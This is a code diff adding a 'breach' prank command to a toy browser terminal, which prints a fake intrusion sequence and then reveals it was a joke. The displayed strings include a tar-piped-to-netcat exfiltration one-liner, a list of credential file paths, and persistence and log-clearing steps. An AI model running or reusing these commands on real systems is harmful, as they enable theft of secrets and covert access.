@@ -16,6 +16,7 @@
   }
   #out div { white-space: pre-wrap; word-break: break-word; }
   #line { display: flex; }
+  #line[hidden] { display: none; }
   #prompt { white-space: pre; }
   #cmd {
     flex: 1; background: transparent; border: 0; outline: 0; color: inherit;
@@ -110,6 +111,7 @@ const commands = {
     print('  joke         - get a random joke');
     print('  8ball <q>    - ask the magic 8-ball a question');
     print('  hack         - "hack" the mainframe (totally fake)');
+    print('  breach       - realistic fake hacker scroll (Esc to skip)');
     print('  matrix       - full-screen Matrix mode (click to exit)');
     print('  color <c>    - green / blue / red / pink / gold / rainbow');
     print('  party        - PARTY MODE');
@@ -171,6 +173,112 @@ const commands = {
     line.hidden = false; cmd.focus();
   },
 };
+
+// ---------- Realistic fake "breach" (nothing real happens!) ----------
+const R = n => Math.floor(Math.random() * n);
+const pick = a => a[R(a.length)];
+const hex = n => Array.from({ length: n }, () => '0123456789abcdef'[R(16)]).join('');
+const ip = () => `10.${R(255)}.${R(255)}.${1 + R(254)}`;
+const ts = () => { const t = performance.now() / 1000; return `[${t.toFixed(6).padStart(12)}]`; };
+const kb = () => (R(9000) + 100) + 'K';
+const files = ['/etc/passwd', '/etc/shadow', '~/.ssh/id_ed25519', '~/.ssh/known_hosts', '~/.aws/credentials',
+  '~/.bash_history', '~/.gitconfig', '~/.config/gh/hosts.yml', '~/.npmrc', '~/Documents/homework_FINAL_v3.docx',
+  '~/.local/share/keyrings/login.keyring', '~/AppData/Local/Google/Chrome/User Data/Default/Login Data',
+  '~/projects/secret-game/.env', '/var/log/auth.log', '~/Pictures/minecraft_builds.zip'];
+const services = [[22, 'ssh', 'OpenSSH 8.9p1'], [80, 'http', 'nginx 1.18.0'], [443, 'https', 'nginx 1.18.0'],
+  [3306, 'mysql', 'MySQL 8.0.32'], [5432, 'postgresql', 'PostgreSQL 14.7'], [6379, 'redis', 'Redis 7.0.8'],
+  [8080, 'http-proxy', 'Jetty 9.4'], [3389, 'ms-wbt-server', 'Microsoft Terminal Services']];
+
+function liveInfo() {
+  const n = navigator;
+  return [
+    `[*] Host fingerprint: ${n.platform || 'unknown'} | ${n.hardwareConcurrency || '?'} CPU cores | ${screen.width}x${screen.height}`,
+    `[*] Locale: ${n.language} | TZ=${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+    `[*] Local time: ${new Date().toLocaleTimeString()} — target is ACTIVE`,
+  ];
+}
+
+function breachPhases() {
+  const target = ip();
+  return [
+    ['$ nmap -sS -sV -T4 ' + target, () => {
+      const L = [`Starting Nmap 7.94 ( https://nmap.org )`, `Nmap scan report for ${target}`, `PORT      STATE  SERVICE        VERSION`];
+      services.forEach(([p, s, v]) => L.push(`${(p + '/tcp').padEnd(9)} open   ${s.padEnd(14)} ${v}`));
+      L.push(`Nmap done: 1 IP address (1 host up) scanned in ${(2 + Math.random() * 4).toFixed(2)} seconds`);
+      return L;
+    }],
+    ['$ ssh -v root@' + target, () => [
+      'OpenSSH_9.6p1, OpenSSL 3.0.13', `debug1: Connecting to ${target} port 22.`, 'debug1: Connection established.',
+      'debug1: Remote protocol version 2.0, remote software version OpenSSH_8.9p1',
+      'debug1: kex: algorithm: curve25519-sha256', 'debug1: kex: host key algorithm: ssh-ed25519',
+      `debug1: Server host key: ssh-ed25519 SHA256:${btoa(hex(24)).slice(0, 43)}`,
+      ...Array.from({ length: 6 }, () => `debug1: Trying private key: /tmp/.k/${hex(8)}`),
+      'debug1: Authentication succeeded (publickey).', `Authenticated to ${target} ([${target}]:22).`,
+      'root@target:~# whoami', 'root',
+    ]],
+    ['root@target:~# dmesg | tail', () => Array.from({ length: 14 }, () => pick([
+      `${ts()} usb 1-${1 + R(4)}: new high-speed USB device number ${R(20)} using xhci_hcd`,
+      `${ts()} usb-storage 1-1:1.0: USB Mass Storage device detected`,
+      `${ts()} sd 0:0:0:0: [sdb] 30253056 512-byte logical blocks: (15.5 GB/14.4 GiB)`,
+      `${ts()} audit: type=1400 apparmor="DENIED" operation="open" pid=${R(9000)}`,
+      `${ts()} EXT4-fs (sda1): re-mounted. Opts: errors=remount-ro`,
+      `${ts()} [UFW BLOCK] IN=eth0 SRC=${ip()} DST=${target} PROTO=TCP DPT=${pick([22, 443, 3389])}`,
+    ]))],
+    ['root@target:~# find / -name "*.key" -o -name ".env" 2>/dev/null | xargs tar czf - | nc ' + ip() + ' 4444', () =>
+      [...files].sort(() => Math.random() - 0.5).flatMap(f => [
+        `-rw-------  1 root root ${kb().padStart(6)}  ${f}`,
+        `  -> sent ${R(900) + 100} packets, sha256=${hex(16)}…`,
+      ])],
+    ['root@target:~# cat ~/.bash_history | tail -n 8', () => [
+      'git push origin main --force', 'sudo rm -rf node_modules', 'npm install', 'python3 game.py',
+      'git commit -m "fixed it for real this time"', 'ping google.com', 'code .', 'exit',
+    ]],
+    ['root@target:~# ./persist.sh --install', () => [
+      ...liveInfo(),
+      `[+] Writing crontab: */5 * * * * /usr/lib/.cache/${hex(6)} >/dev/null 2>&1`,
+      `[+] Patching /etc/ssh/sshd_config (PermitRootLogin yes)`,
+      `[+] Disabling firewall... OK`,
+      `[+] Encrypting ~/Documents with AES-256-GCM, key=${hex(32)}`,
+      ...[...files].sort(() => Math.random() - 0.5).map(f => `    encrypted ${f.replace('~', '/home/' + user)} -> .${hex(6)}.locked`),
+      `[+] Clearing logs: /var/log/auth.log /var/log/syslog ... OK`,
+    ]],
+  ];
+}
+
+let breachStop = false;
+async function breach() {
+  line.hidden = true; breachStop = false;
+  const stop = e => { if (e.key === 'Escape') breachStop = true; };
+  addEventListener('keydown', stop);
+  const saved = { rain: rainColor, border: term.style.borderColor, color: term.style.color };
+  rainColor = '#ff3344';
+  for (const [title, gen] of breachPhases()) {
+    if (breachStop) break;
+    await type(title, 22);
+    await sleep(250);
+    for (const l of gen()) {
+      if (breachStop) break;
+      print(l, l.startsWith('debug1') || /^\[\s/.test(l) ? 'dim' : '');
+      await sleep(25 + R(70));
+    }
+    await sleep(400);
+  }
+  removeEventListener('keydown', stop);
+  if (!breachStop) {
+    document.body.classList.add('shake');
+    term.style.borderColor = '#ff3344'; term.style.color = '#ff3344';
+    print(''); await type('!!! SYSTEM COMPROMISED — ALL FILES ENCRYPTED !!!', 45);
+    await sleep(2500);
+    document.body.classList.remove('shake');
+  }
+  term.style.borderColor = saved.border; term.style.color = saved.color; rainColor = saved.rain;
+  print('');
+  await type('😂 JUST KIDDING! Nothing happened. Every line above was made up by USB-OS.', 25);
+  await type('   Your computer and files are totally fine. Gotcha!', 25);
+  say('Just kidding! Gotcha!');
+  line.hidden = false; cmd.focus();
+}
+commands.breach = breach;
 
 async function run(input) {
   print(promptEl.textContent + input);
